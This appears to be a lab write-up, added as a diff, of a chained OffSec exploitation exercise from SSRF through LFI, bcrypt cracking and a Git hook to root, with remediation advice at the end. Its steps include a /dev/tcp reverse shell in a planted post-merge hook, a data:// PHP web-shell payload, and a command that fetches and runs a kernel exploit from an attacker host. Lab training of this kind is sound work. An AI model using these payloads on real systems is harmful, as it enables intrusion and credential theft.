@@ -1,0 +1,420 @@
+================================================================================
+
+   ██████╗ ███████╗███████╗███████╗███████╗ ██████╗
+  ██╔═══██╗██╔════╝██╔════╝██╔════╝██╔════╝██╔════╝
+  ██║   ██║█████╗  █████╗  ███████╗█████╗  ██║
+  ██║   ██║██╔══╝  ██╔══╝  ╚════██║██╔══╝  ██║
+  ╚██████╔╝██║     ██║     ███████║███████╗╚██████╗
+   ╚═════╝ ╚═╝     ╚═╝     ╚══════╝╚══════╝ ╚═════╝
+
+  Production — Chained Exploitation Lab Writeup
+  Platform:  OffSec Labs (Intermediate)
+  Areas:     Web App Pentesting, Password Cracking, Privesc, Version Control
+
+================================================================================
+  Target: 192.168.71.117
+  Attacker: 10.13.71.50 (Kali Linux)
+  Date: 2026-06-05
+  Flags: 2/2 | XP: 20/20 | Time: 25m 59s
+================================================================================
+
+
+[0x00] Lab Overview
+================================================================================
+
+本 Lab 模擬一個配置不當的生產環境，透過多階段漏洞串接（Chained Exploitation）
+從外部偵查一路打到 root。攻擊鏈涵蓋 SSRF、LFI、資料庫憑證提取、bcrypt 雜湊
+破解、Git hook 提權與 sudo 濫用。
+
+目標系統：Ubuntu 22.04, Kernel 6.8.0
+開放服務：SSH(22), HTTP(80/internal), Flask(5000)
+系統使用者：james, auth, ava, ubuntu
+
+Attack Chain:
+  SSRF → SSH(auth) → Port Forward → LFI → MySQL → Crack bcrypt
+  → SSH(james) → sudo git merge as ava → sudo git → root
+
+Flags:
+  - /root/proof.txt      → 8b4524b69917fbef38ad893f1046049f
+  - /home/ava/local.txt  → bab5c50fa70837290973f3d1669e0dcf
+
+
+[0x01] Reconnaissance
+================================================================================
+
+Nmap 掃描：
+
+  nmap -sC -sV -vv 192.168.71.117
+
+結果：
+  PORT     STATE SERVICE  VERSION
+  22/tcp   open  ssh      OpenSSH
+  5000/tcp open  http     Python/Flask
+
+Port 5000 — Flask 登入系統
+  首頁無特別內容，使用 ffuf/gobuster 列舉路徑：
+
+  ffuf -u http://192.168.71.117:5000/FUZZ -w /usr/share/wordlists/dirb/big.txt
+
+  發現：
+    /login           [200] — 登入表單
+    /forgot-password [200] — 靜態提示頁
+
+
+[0x02] SSRF — 攔截內部憑證 (Port 5000)
+================================================================================
+
+瀏覽 /login 頁面並測試登入，透過 BurpSuite 或 Caido 攔截 request，
+發現 POST body 包含隱藏參數：
+
+  username=test&password=test&authURL=http://127.0.0.1:8081
+
+authURL 指向內部的認證 server。嘗試將 authURL 重定向到攻擊機，
+測試 app 是否會將內部認證資訊送出。
+
+攻擊步驟：
+
+  # Terminal 1 — 攻擊機開 listener
+  nc -lvnp 9000
+
+  # Terminal 2 — 觸發 SSRF，將 authURL 指向攻擊機
+  curl -X POST "http://192.168.71.117:5000/login" \
+    --data "username=test&password=test&authURL=http://10.13.71.50:9000"
+
+nc 攔截到的 request：
+
+  GET / HTTP/1.1
+  Host: 10.13.71.50:9000
+  Authorization: Basic YXV0aDpTdXBlclNlY3JldFBhNTV3MHJkIQ==
+  ...
+
+Server 使用 HTTP Basic Authentication。解碼 Base64：
+
+  echo "YXV0aDpTdXBlclNlY3JldFBhNTV3MHJkIQ==" | base64 -d ; echo
+  auth:SuperSecretPa55w0rd!
+
+取得 SSH 憑證：
+  Username: auth
+  Password: SuperSecretPa55w0rd!
+
+
+[0x03] SSH — Initial Access
+================================================================================
+
+使用 SSRF 取得的憑證 SSH 登入：
+
+  ssh auth@192.168.71.117
+  Password: SuperSecretPa55w0rd!
+
+列舉內部監聽服務：
+
+  ss -natpl
+
+  LISTEN  127.0.0.1:80    → Apache (僅內部存取)
+  LISTEN  0.0.0.0:5000    → Flask
+  LISTEN  0.0.0.0:22      → SSH
+
+關鍵發現：Port 80 (Apache) 僅監聽在 127.0.0.1，外部無法直接存取。
+需要做 SSH Port Forwarding 才能從攻擊機瀏覽。
+
+  ssh -L 80:127.0.0.1:80 auth@192.168.71.117
+
+
+[0x04] LFI — 讀取 PHP 原始碼 (Port 80)
+================================================================================
+
+Port forwarding 後瀏覽 http://127.0.0.1，看到主網站。
+進入 /var/www/html 觀察檔案結構，發現 config.php、reserve.php 等
+但 auth 使用者無法直接讀取 PHP 原始碼。
+
+網站首頁有「Reserve a Meeting」功能。填入表單後被導向：
+
+  http://127.0.0.1/reserve.php?reservation=d41d8cd98f00b204e9800998ecf8427e.txt
+
+reservation 參數直接傳入 include() — 存在 LFI 漏洞。
+使用 PHP filter 以 base64 編碼讀取 PHP 原始碼：
+
+  http://127.0.0.1/reserve.php?reservation=php://filter/convert.base64-encode/resource=config.php
+
+解碼 base64 得到 config.php：
+
+  <?php
+  $server = "localhost";
+  $DBUser = "productionDBUser";
+  $DBPassword = "productionDBPassword0!";
+  $DBName = "production";
+
+  try{
+      $conn = mysqli_connect($server, $DBUser, $DBPassword, $DBName);
+  }
+  catch (mysqli_sql_exception $e) {
+      echo "Could not connect" . $e->getMessage();
+  }
+  ?>
+
+取得 MySQL 憑證：
+  User:     productionDBUser
+  Password: productionDBPassword0!
+  Database: production
+
+
+[0x05] MySQL — 提取 bcrypt 雜湊
+================================================================================
+
+從 auth 的 SSH session 連接資料庫：
+
+  mysql -u productionDBUser -pproductionDBPassword0!
+
+  mysql> show databases;
+  +--------------------+
+  | Database           |
+  +--------------------+
+  | production         |
+  | information_schema |
+  | performance_schema |
+  +--------------------+
+
+  mysql> use production;
+  mysql> show tables;
+  +-----------------------+
+  | Tables_in_production  |
+  +-----------------------+
+  | users                 |
+  +-----------------------+
+
+  mysql> select * from users;
+  +----------+--------------------------------------------------------------+
+  | username | password                                                     |
+  +----------+--------------------------------------------------------------+
+  | james    | $2a$12$xkBkekThPZCGr4HdQeTZWOVw9ii9WYM/MgD52V7sSXukjKj/7QPnO |
+  +----------+--------------------------------------------------------------+
+
+取得 james 的 bcrypt hash（$2a$12$ = bcrypt, cost factor 12）。
+
+
+[0x06] 破解 bcrypt — 取得 james 密碼
+================================================================================
+
+將 hash 存到攻擊機上：
+
+  echo '$2a$12$xkBkekThPZCGr4HdQeTZWOVw9ii9WYM/MgD52V7sSXukjKj/7QPnO' > hash.txt
+
+直接用 rockyou 不會破解成功，必須搭配 rules（規則檔）進行變體攻擊：
+
+  hashcat -m 3200 -r /usr/share/hashcat/rules/best64.rule hash.txt /usr/share/wordlists/rockyou.txt
+
+破解結果：
+
+  $2a$12$xkBkekThPZCGr4HdQeTZWOVw9ii9WYM/MgD52V7sSXukjKj/7QPnO:thedecember
+
+取得密碼：thedecember
+
+
+[0x07] 橫向移動 — SSH as james
+================================================================================
+
+使用破解出的密碼登入 james：
+
+  ssh james@192.168.71.117
+  Password: thedecember
+
+檢查 sudo 權限：
+
+  $ sudo -l
+  [sudo] password for james:
+
+  User james may run the following commands:
+      (ava : ava) /usr/bin/git -C /opt/TestingRepo merge *
+
+關鍵發現：
+  james 可以 ava 的身份 在 /opt/TestingRepo 中執行 git merge。
+  Git 的 post-merge hook 會在 merge 完成後自動執行。
+  如果我們能植入惡意 hook，它將以 ava 身份運行。
+
+
+[0x08] Git Post-Merge Hook — 提權到 ava
+================================================================================
+
+利用 /opt/TestingRepo/ 的 ACL 寫入權限，建立新 branch、植入 hook、
+然後透過 sudo 以 ava 身份觸發 merge。
+
+步驟 1 — 建立新 branch 並 commit 新檔案：
+
+  cd /opt/TestingRepo
+  git checkout -b hacked
+  echo testing > newFile
+  git add newFile
+  git commit -m "hacked this"
+
+步驟 2 — 植入惡意 post-merge hook（reverse shell）：
+
+  cat > /opt/TestingRepo/.git/hooks/post-merge << 'EOF'
+  #!/bin/bash
+  sh -i >& /dev/tcp/10.13.71.50/9001 0>&1
+  EOF
+  chmod +x /opt/TestingRepo/.git/hooks/post-merge
+
+步驟 3 — 切回 master，在攻擊機開 listener：
+
+  # 在 james shell 裡
+  git checkout master
+
+  # 在攻擊機開另一個 terminal
+  nc -lvnp 9001
+
+步驟 4 — 以 ava 身份執行 git merge，觸發 hook：
+
+  sudo -u ava /usr/bin/git -C /opt/TestingRepo merge hacked
+
+攻擊機收到 ava 的 reverse shell：
+
+  $ whoami
+  ava
+
+讀取 user flag：
+
+  $ cat /home/ava/local.txt
+  bab5c50fa70837290973f3d1669e0dcf
+
+
+[0x09] Sudo Git — 提權到 root
+================================================================================
+
+檢查 ava 的 sudo 權限：
+
+  $ sudo -l
+  User ava may run the following commands:
+      (ALL : ALL) NOPASSWD: /usr/bin/git
+
+ava 可以 root 身份執行任意 git 命令。
+利用 GTFOBins — git 的 pager 功能取得 root shell：
+
+  sudo git branch --help config
+
+進入 less pager 後輸入：
+
+  !/bin/bash
+
+取得 root：
+
+  # id
+  uid=0(root) gid=0(root) groups=0(root)
+
+  # cat /root/proof.txt
+  8b4524b69917fbef38ad893f1046049f
+
+
+[0x0A] Flags
+================================================================================
+
+  proof.txt (root):  8b4524b69917fbef38ad893f1046049f
+  local.txt (ava):   bab5c50fa70837290973f3d1669e0dcf
+
+
+[0x0B] 非預期解 — LFI RCE + CVE-2026-31431 (Copy Fail)
+================================================================================
+
+在 Step 4 的 LFI 中，reserve.php 的 include() 也支援 data:// wrapper，
+可直接取得 RCE 而不需要 SSH 存取：
+
+  curl -s "http://TARGET/reserve.php?\
+  reservation=data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7ID8%2B\
+  &cmd=id"
+
+  → uid=33(www-data)
+
+取得 www-data reverse shell 後，利用 CVE-2026-31431（Copy Fail）直接
+提權到 root。此為 Linux kernel algif_aead 模組的 page cache corruption
+漏洞（2026 年 4 月揭露），732 bytes Python script 即可通殺 2017 年後
+所有 Linux 發行版，無需 race condition 或 kernel offset。
+
+  curl http://ATTACKER:8000/a.py -o /tmp/a.py
+  python3 /tmp/a.py
+  # uid=0(root)
+
+此路徑僅需 3 步（Recon → LFI RCE → Kernel LPE），跳過了完整攻擊鏈中
+SSRF、SSH、bcrypt cracking、Git hook 等環節，屬於非預期解。
+
+
+[0x0C] 攻擊鏈總結
+================================================================================
+
+預期路徑 (9 steps):
+
+  ┌──────────┐   ┌──────────┐   ┌──────────┐   ┌──────────┐
+  │  Recon   │──>│  SSRF    │──>│  SSH     │──>│  Port    │
+  │  nmap    │   │  authURL │   │  auth    │   │  Forward │
+  │  22,5000 │   │  nc cap  │   │  Super   │   │  :80     │
+  │          │   │  Basic   │   │  Secret  │   │          │
+  └──────────┘   │  auth    │   │  Pa55w0  │   └──────────┘
+                 └──────────┘   │  rd!     │        │
+                                └──────────┘        │
+                                               ┌────▼─────┐
+                 ┌──────────┐   ┌──────────┐   │  LFI     │
+                 │  SSH     │<──│  Crack   │<──│  PHP     │
+                 │  james   │   │  bcrypt  │   │  filter  │
+                 │  the     │   │  hashcat │   │  config  │
+                 │  december│   │  rules   │   │  .php    │
+                 └────┬─────┘   └──────────┘   └──────────┘
+                      │                              │
+                      │         ┌──────────┐   ┌─────▼────┐
+                      │         │  Crack   │<──│  MySQL   │
+                      │         │  bcrypt  │   │  james   │
+                      │         │  hashcat │   │  hash    │
+                      │         └──────────┘   └──────────┘
+                      │
+                 ┌────▼─────┐   ┌──────────┐   ┌──────────┐
+                 │  sudo    │──>│  ava     │──>│  ROOT    │
+                 │  -u ava  │   │  sudo    │   │          │
+                 │  git     │   │  git     │   │  proof   │
+                 │  merge   │   │  help    │   │  .txt    │
+                 │  + hook  │   │  !/bash  │   │          │
+                 └──────────┘   └──────────┘   └──────────┘
+
+非預期路徑 (3 steps):
+
+  Recon → LFI RCE (data://) → CVE-2026-31431 Copy Fail → ROOT
+
+
+[0x0D] 修復建議
+================================================================================
+
+1. SSRF (Port 5000 — Flask app)
+   - 移除使用者可控的 authURL 參數，改為 server-side 設定
+   - 使用 URL allowlist 限制可存取的目標
+   - 不要在 HTTP request 中攜帶硬編碼憑證
+   - 應使用環境變數或 secret manager 管理認證資訊
+
+2. LFI (Port 80 — reserve.php)
+   - 不要將使用者輸入直接傳給 include()
+   - 使用 basename() + allowlist 限制可包含的檔案
+   - 在 php.ini 中設定 allow_url_include = Off
+   - 禁用不必要的 stream wrappers (data://, php://input)
+
+3. 資料庫憑證與密碼政策
+   - 使用強密碼政策（避免字典單字如 "thedecember"）
+   - bcrypt cost factor 建議 ≥ 14
+   - 資料庫使用者應遵循最小權限原則
+   - 不要在 PHP config 檔案中硬編碼密碼
+
+4. Git Repository ACL
+   - /opt/TestingRepo/ 不應允許 james 寫入 hooks 目錄
+   - 移除過度寬鬆的 ACL 權限
+   - 考慮使用 core.hooksPath 限制 hook 來源
+
+5. Sudo 配置
+   - james: git merge as ava 應移除或限制為 --no-hooks
+   - ava: 不應授予完整 /usr/bin/git 的 sudo 權限
+   - 如必須使用 git，限制子命令且加上 NOEXEC 標籤
+   - 參考: https://gtfobins.github.io/gtfobins/git/
+
+6. Kernel 更新
+   - 及時修補 CVE-2026-31431 (Copy Fail)
+   - 禁用不必要的 kernel 模組:
+     echo "install algif_aead /bin/false" > /etc/modprobe.d/disable-algif-aead.conf
+     rmmod algif_aead 2>/dev/null
+
+
+================================================================================
+  END OF WRITEUP
+================================================================================
